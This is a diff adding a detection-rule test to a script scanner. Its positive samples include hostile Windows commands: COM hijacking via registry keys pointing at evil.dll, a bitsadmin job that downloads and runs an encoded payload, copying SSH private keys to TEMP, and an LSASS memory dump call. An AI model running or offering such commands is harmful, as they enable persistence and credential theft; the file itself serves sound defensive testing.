@@ -1359,3 +1359,94 @@ def test_injection_lsa_ppl_and_powershell_logging_rules_with_low_fp() -> None:
             rust_result = scripts.analyze(text.encode("utf-8"), name)
             assert signal not in rust_result.signals, (name, rust_result.signals)
             assert rust_result.signals == py_result.signals, name
+
+
+def test_com_hijack_bits_ssh_and_lsass_api_rules_with_low_fp() -> None:
+    positives = (
+        (
+            'reg add "HKCU\\Software\\Classes\\CLSID\\{11111111-2222-3333-4444-555555555555}\\InprocServer32" '
+            '/ve /d "C:\\Users\\Public\\evil.dll" /t REG_SZ /f\r\n',
+            "com.bat",
+            "persist_com_hijack",
+        ),
+        (
+            "$k = [Microsoft.Win32.Registry]::CurrentUser.CreateSubKey("
+            "'Software\\Classes\\CLSID\\{11111111-2222-3333-4444-555555555555}\\InprocServer32'); "
+            "$k.SetValue('', 'C:\\Temp\\evil.dll')\n",
+            "com.ps1",
+            "persist_com_hijack",
+        ),
+        (
+            "bitsadmin /create job /addfile job http://x/a.exe C:\\temp\\a.exe "
+            "/SetNotifyCmdLine job powershell.exe -enc AAA /resume job\r\n",
+            "bits.bat",
+            "bitsadmin_notify_exec",
+        ),
+        (
+            'copy "%USERPROFILE%\\.ssh\\id_rsa" "%TEMP%\\k.dat"\r\n',
+            "ssh.bat",
+            "credential_ssh_key_steal",
+        ),
+        (
+            'Compress-Archive -Path "$env:USERPROFILE\\.ssh\\id_ed25519" '
+            '-DestinationPath "$env:TEMP\\k.zip"\n',
+            "ssh.ps1",
+            "credential_ssh_key_steal",
+        ),
+        (
+            "MiniDumpWriteDump(h, pid, f, 0, 0, 0, 0); // target lsass.exe\n",
+            "dump.ps1",
+            "credential_dump",
+        ),
+    )
+    negatives = (
+        (
+            'reg query "HKCU\\Software\\Classes\\CLSID\\{11111111-2222-3333-4444-555555555555}\\InprocServer32" /ve\r\n',
+            "com-query.bat",
+            "persist_com_hijack",
+        ),
+        (
+            'reg add "HKCU\\Software\\Classes\\CLSID\\{11111111-2222-3333-4444-555555555555}\\InprocServer32" '
+            '/ve /d "C:\\Program Files\\Vendor\\app.dll" /t REG_SZ /f\r\n',
+            "com-legit.bat",
+            "persist_com_hijack",
+        ),
+        (
+            "bitsadmin /transfer job http://x/a.exe C:\\temp\\a.exe\r\n",
+            "bits-plain.bat",
+            "bitsadmin_notify_exec",
+        ),
+        (
+            'copy "%USERPROFILE%\\.ssh\\id_rsa.pub" "%TEMP%\\k.pub"\r\n',
+            "ssh-pub.bat",
+            "credential_ssh_key_steal",
+        ),
+        (
+            'ssh-keygen -t ed25519 -f "$env:USERPROFILE\\.ssh\\id_ed25519"\n',
+            "ssh-gen.ps1",
+            "credential_ssh_key_steal",
+        ),
+        (
+            "MiniDumpWriteDump(h, pid, f, 0, 0, 0, 0); // target notepad.exe\n",
+            "dump-other.ps1",
+            "credential_dump",
+        ),
+    )
+    for text, name, signal in positives:
+        py_result = scripts._analyze_python_text(text, scripts.guess_kind(text, "." + name.rsplit(".", 1)[1]))
+        assert signal in py_result.signals, (name, py_result.signals)
+        if _rust_script_ready():
+            rust_result = scripts.analyze(text.encode("utf-8"), name)
+            assert signal in rust_result.signals, (name, rust_result.signals)
+            assert rust_result.signals == py_result.signals, name
+    for text, name, signal in negatives:
+        py_result = scripts._analyze_python_text(text, scripts.guess_kind(text, "." + name.rsplit(".", 1)[1]))
+        assert signal not in py_result.signals, (name, py_result.signals)
+        if _rust_script_ready():
+            rust_result = scripts.analyze(text.encode("utf-8"), name)
+            assert signal not in rust_result.signals, (name, rust_result.signals)
+            assert rust_result.signals == py_result.signals, name
+
+    empty = scripts._script_result_from_evidence([], "ps1", truncated=True)
+    assert empty.score == 0.0 and empty.signals == [] and empty.evidence == []
+    assert empty.reasons == ["脚本超过 4MB 文本上限，仅分析前 4MB"]
